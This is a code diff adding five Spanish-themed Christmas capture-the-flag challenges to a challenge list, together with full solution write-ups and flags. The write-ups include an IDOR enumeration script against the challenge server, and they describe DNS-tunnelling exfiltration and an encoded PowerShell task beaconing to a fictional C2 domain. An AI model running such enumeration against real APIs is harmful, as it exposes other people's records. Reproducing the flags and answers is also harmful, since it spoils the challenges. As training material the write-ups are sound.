@@ -296,6 +296,36 @@ CHALLENGES = [
  "was supposed to be off the air. Chispa recorded the broadcast and noticed beeps mixed "
  "into the carol. Analyze `radio_polo.wav` to recover the hidden message and find out "
  "where they plan to take Santa."),
+(70, "La Invitacion Equivocada", "Web", 100, "2026-12-15", "easy",
+ "http://chals.tropicalhunters.com:9016",
+ "Chispa runs in with coffee spilled on her sleeve: the Troublemakers are throwing a "
+ "Christmas Eve posada and one of their elves sent the invitation to the wrong person. "
+ "The personal link only shows Sloty's own guest entry, but if there is a party there is "
+ "a guest list, and the gang leader has to be on it. Find out who is going, what they "
+ "were asked to bring, and what instructions only the leader received."),
+(71, "La Red del Taller", "Forensics", 150, "2026-12-15", "medium", None,
+ "The firewall swears nothing left the workshop's network overnight: no odd downloads, "
+ "no emails with attachments, no connections to strange sites. But the temporary elf's "
+ "machine was unusually chatty with the domain controller right before midnight. "
+ "Analyze `taller.pcap`, find out what actually left, and rebuild it."),
+(72, "La Hora del Alumbrado", "Forensics", 200, "2026-12-15", "medium", None,
+ "The workshop's lights flickered all night like a discotheque and nobody admits to "
+ "touching the lighting controller. A full triage of the machine is provided: its "
+ "scheduled tasks, its log, the firewall log, and its configuration. The controller and "
+ "its logs run in UTC. Reconstruct the whole story: what happened, at what time, who "
+ "scheduled it, and what they hid in those lights."),
+(73, "Prueba de Vida", "Crypto", 100, "2026-12-15", "easy",
+ None,
+ "A ransom note arrives at the workshop's mailbox claiming Santa is being held, with a "
+ "'proof of life' photo attached. The kidnappers boast that the picture was run through "
+ "their own 9-letter cipher, the same one they use for everything, and that nobody has "
+ "ever broken it. Open `prueba_de_vida.png.carbon` and see for yourself."),
+(74, "El PDF Tiene Historial", "Forensics", 100, "2026-12-15", "easy", None,
+ "The ransom demands arrive as a PDF sent from an account inside the workshop: cookies, "
+ "the sleigh, taking Krampus off the naughty list, the usual. The file is heavier than a "
+ "single page should be, and its modification date does not match its creation date: "
+ "someone wrote it, thought better of it, and corrected it before sending. Recover what "
+ "`exigencias.pdf` said before it was fixed."),
 ]
 
 # Fully written technical write-ups (verified flags), keyed by challenge id.
@@ -2659,6 +2689,213 @@ destination in the broadcast. The collector's piece for day 10 is `y`.
 
 ```
 TH{tonos_del_villancico_59}
+```
+"""
+
+WRITEUPS[70] = r"""
+## Analysis
+
+The personal invitation link is `/invitacion?c=<base64>`, which decodes to a
+guest code such as `TRV-0007`. The page itself renders nothing; it just
+fetches `/api/invitados/<same base64 string>` and dumps whatever JSON comes
+back. The API performs no authorization beyond matching that code to a
+record, and the codes are small sequential integers, `TRV-0000` upward. A
+textbook IDOR: any code decodes and resolves to someone else's invitation.
+
+## Exploitation
+
+Enumerate `TRV-0000` through `TRV-0030`, base64-encoding each code before
+querying the API directly.
+
+```python
+import base64
+import requests
+
+base = "http://chals.tropicalhunters.com:9016/api/invitados/"
+for i in range(31):
+    code = f"TRV-{i:04d}"
+    token = base64.b64encode(code.encode()).decode()
+    print(code, requests.get(base + token).json())
+```
+
+Every regular guest comes back with `"lista": "general"`. `TRV-0023` stands
+apart with `"lista": "privada"`: it is the gang leader's own invitation,
+naming the venue (`"mesa": "principal"`), what he is bringing ("la carga
+grande, roja y barbuda"), and an instruction meant for no one else (bring a
+coat, it is near 0 °C up there).
+
+## Flag
+
+```
+TH{invitacion_ajena_a_la_posada_88}
+```
+"""
+
+WRITEUPS[71] = r"""
+## Analysis
+
+`taller.pcap` is mostly decoy traffic: bare TCP handshakes to port 443 with
+no payload, and routine DNS lookups for the workshop's own services (`wpad`,
+`intranet`, `correo`, the domain controller's `_ldap._tcp` record). One
+host, `10.12.24.37`, additionally resolves hundreds of names under
+`x.traviesos-c2.lat`, each shaped `NNN-<label>.x.traviesos-c2.lat`, every
+one answered with the same sinkhole address. The numeric prefix is a chunk
+index and the label is Base32 data, so the DNS queries themselves are the
+exfiltration channel: nothing ever crossed the firewall on an obviously
+suspicious port, because it never had to leave port 53.
+
+## Exploitation
+
+Pull every query from that host, sort by the embedded index, concatenate
+the Base32 labels, and decode.
+
+```python
+import base64
+import re
+import subprocess
+
+out = subprocess.run(
+    ["tcpdump", "-r", "taller.pcap", "-nn", "host", "10.12.24.37"],
+    capture_output=True, text=True,
+).stdout
+
+chunks = {}
+for m in re.finditer(r"(\d+)-([a-z0-9]+)\.x\.traviesos-c2\.lat", out):
+    chunks[int(m.group(1))] = m.group(2)
+
+payload = "".join(chunks[i] for i in sorted(chunks)).upper()
+payload += "=" * (-len(payload) % 8)
+open("exfil.pdf", "wb").write(base64.b32decode(payload))
+```
+
+The 116 reassembled chunks form a valid PDF titled `mapa_ruta`, authored by
+`elfo.temporal`: a hand-drawn route to "the isthmus", the delivery note
+"carga grande, roja, barbuda", and the flag in its content stream.
+
+## Flag
+
+```
+TH{susurros_por_dns_57}
+```
+"""
+
+WRITEUPS[72] = r"""
+## Analysis
+
+The triage bundle documents `ALUMBRADO-01` (10.12.24.50), the workshop's
+lighting controller. Of the five exported scheduled tasks, `ActualizarFocos.xml`
+stands out: it was registered by `TALLER\elfo.temporal` instead of the usual
+`chispa.admin`, runs hidden, and launches a Base64/UTF-16 `-EncodedCommand`.
+Decoded, that PowerShell script:
+
+1. Reads its own task's `StartBoundary` and converts it to Central America
+   time, formatted `yyyyMMddHHmm`, to build an XOR key.
+2. Uses that key to decrypt the `patron_extra` field of `alumbrado.ini`.
+3. Writes the result to `patron_activo.txt`, beacons the hostname to
+   `traviesos-c2.lat/alumbrado/ok`, and restarts the controller service.
+
+The controller and its logs run in UTC, and the task's `StartBoundary` is
+already given with its own `-06:00` offset, so the key is just that
+timestamp, formatted the way the script says.
+
+## Exploitation
+
+```python
+import base64
+
+ini = open("config/alumbrado.ini").read()
+b64 = ini.split("patron_extra=")[1].split()[0]
+data = base64.b64decode(b64)
+
+key = b"202612050230"  # StartBoundary 2026-12-05T02:30:00-06:00 -> yyyyMMddHHmm
+plain = bytes(b ^ key[i % len(key)] for i, b in enumerate(data))
+print(plain.decode())
+```
+
+The recovered text is addressed "solo para el Jefe": a blink-SOS signal on
+the main tree, repeated three times a night, and the flag.
+
+## Flag
+
+```
+TH{la_hora_del_alumbrado_72}
+```
+"""
+
+WRITEUPS[73] = r"""
+## Analysis
+
+The ransom note claims the proof-of-life photo was run through "our 9-letter
+cipher, the one we always use, never broken." `prueba_de_vida.png.carbon` is
+otherwise opaque, but every PNG begins with the same fixed 16 bytes: the
+8-byte signature, the 4-byte length of the first chunk (always `0x0D` for
+`IHDR`), and the ASCII marker `IHDR` itself. XORing those known plaintext
+bytes against the ciphertext recovers the keystream, which repeats every 9
+bytes, exactly the length the kidnappers bragged about.
+
+## Exploitation
+
+```python
+data = open("prueba_de_vida.png.carbon", "rb").read()
+known = bytes.fromhex("89504e470d0a1a0a0000000d") + b"IHDR"
+keystream = bytes(c ^ k for c, k in zip(data, known))
+print(keystream)
+```
+
+The keystream is `CARBONITO` repeating, a 9-letter pun on the `.carbon`
+extension. XOR-ing the whole file with that key restores a valid PNG.
+
+```python
+key = b"CARBONITO"
+plain = bytes(b ^ key[i % len(key)] for i, b in enumerate(data))
+open("prueba_de_vida.png", "wb").write(plain)
+```
+
+The image shows Santa's hat through a window, the location clue "cobija,
+agua dulce, niebla y robles", and the flag.
+
+## Flag
+
+```
+TH{rescate_sin_pagar_65}
+```
+"""
+
+WRITEUPS[74] = r"""
+## Analysis
+
+`exigencias.pdf` contains two `%%EOF` markers: it was saved once, edited,
+and saved again as an incremental update, the normal way PDF editors append
+changes without rewriting the whole file. The second trailer carries
+`/Prev 1060`, pointing back at the first xref table, and its own xref only
+redefines objects `3`, `6`, and `7` (a new page content stream and a later
+`ModDate`). Nothing in the incremental-update model deletes superseded
+objects, so object `4`, the original page content from the first save, is
+still sitting untouched inside the file.
+
+## Exploitation
+
+```python
+import re
+import zlib
+
+data = open("exigencias.pdf", "rb").read()
+
+for obj in (4, 7):  # 4 = original content, 7 = corrected content
+    m = re.search(rf"{obj} 0 obj.*?stream\r?\n(.*?)endstream".encode(), data, re.S)
+    print(f"--- object {obj} ---")
+    print(zlib.decompress(m.group(1)).decode())
+```
+
+Object 4, the pre-correction version, still contains a line removed from the
+final letter: "Los esperamos desde los 3.400 metros, donde el aire es fino y
+el frío es de verdad", the altitude and conditions of the meeting point,
+along with the flag.
+
+## Flag
+
+```
+TH{el_pdf_tiene_historial_97}
 ```
 """
 
